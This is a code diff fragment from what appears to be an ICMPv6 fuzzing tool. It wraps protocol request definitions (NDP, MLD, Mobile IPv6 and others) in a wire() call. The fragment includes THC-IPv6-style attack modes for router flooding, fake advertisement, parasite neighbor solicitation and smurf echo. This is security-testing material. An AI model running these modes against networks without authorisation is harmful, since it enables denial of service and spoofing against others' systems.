+                self.session.connect(wire(echo_request))
             if self.is_request_enabled("ICMPv6_Echo_Reply"):
-                self.session.connect(echo_reply)
+                self.session.connect(wire(echo_reply))
 
             # MLD
             if self.is_request_enabled("ICMPv6_MLD_Query"):
-                self.session.connect(mld_query)
+                self.session.connect(wire(mld_query))
             if self.is_request_enabled("ICMPv6_MLDv2_Report"):
-                self.session.connect(mld_report)
+                self.session.connect(wire(mld_report))
 
             # NDP (high-value targets for NDP attacks)
             if self.is_request_enabled("ICMPv6_Router_Solicitation"):
-                self.session.connect(router_solicitation)
+                self.session.connect(wire(router_solicitation))
             if self.is_request_enabled("ICMPv6_Router_Advertisement"):
-                self.session.connect(router_advertisement)
+                self.session.connect(wire(router_advertisement))
             if self.is_request_enabled("ICMPv6_Neighbor_Solicitation"):
-                self.session.connect(neighbor_solicitation)
+                self.session.connect(wire(neighbor_solicitation))
             if self.is_request_enabled("ICMPv6_Neighbor_Advertisement"):
-                self.session.connect(neighbor_advertisement)
+                self.session.connect(wire(neighbor_advertisement))
             if self.is_request_enabled("ICMPv6_Redirect"):
-                self.session.connect(redirect)
+                self.session.connect(wire(redirect))
 
             # Mobile IPv6
             if self.is_request_enabled("ICMPv6_HAAD_Request"):
-                self.session.connect(haad_request)
+                self.session.connect(wire(haad_request))
             if self.is_request_enabled("ICMPv6_HAAD_Reply"):
-                self.session.connect(haad_reply)
+                self.session.connect(wire(haad_reply))
 
             # SEND
             if self.is_request_enabled("ICMPv6_CPS"):
-                self.session.connect(cps)
+                self.session.connect(wire(cps))
 
             # MRD
             if self.is_request_enabled("ICMPv6_MRD_Advertisement"):
-                self.session.connect(mrd_advertisement)
+                self.session.connect(wire(mrd_advertisement))
 
             # Node Information
             if self.is_request_enabled("ICMPv6_NI_Query"):
-                self.session.connect(ni_query)
+                self.session.connect(wire(ni_query))
             if self.is_request_enabled("ICMPv6_NI_Reply"):
-                self.session.connect(ni_reply)
+                self.session.connect(wire(ni_reply))
 
         # === PHASE 5 continued: THC-IPv6 Attack Modes ===
         # These come last as they are more specialized attacks
         if (attack_mode == "flood" or attack_mode == "normal") and self.is_request_enabled(
             "ICMPv6_Flood_Router"
         ):
-            self.session.connect(flood_router)
+            self.session.connect(wire(flood_router))
 
         if (attack_mode == "spoof" or attack_mode == "normal") and self.is_request_enabled(
             "ICMPv6_Fake_Advertiser"
         ):
-            self.session.connect(fake_advertiser)
+            self.session.connect(wire(fake_advertiser))
 
         if (attack_mode == "parasite" or attack_mode == "normal") and self.is_request_enabled(
             "ICMPv6_Parasite_NS"
         ):
-            self.session.connect(parasite_ns)
+            self.session.connect(wire(parasite_ns))
 
         if (attack_mode == "smurf" or attack_mode == "normal") and self.is_request_enabled(
             "ICMPv6_Smurf_Echo"
         ):
-            self.session.connect(smurf_echo)
+            self.session.connect(wire(smurf_echo))
 
     def setup_custom_monitors(self) -> Optional[List[BaseMonitor]]:
         """Setup ICMPv6-specific monitors"""
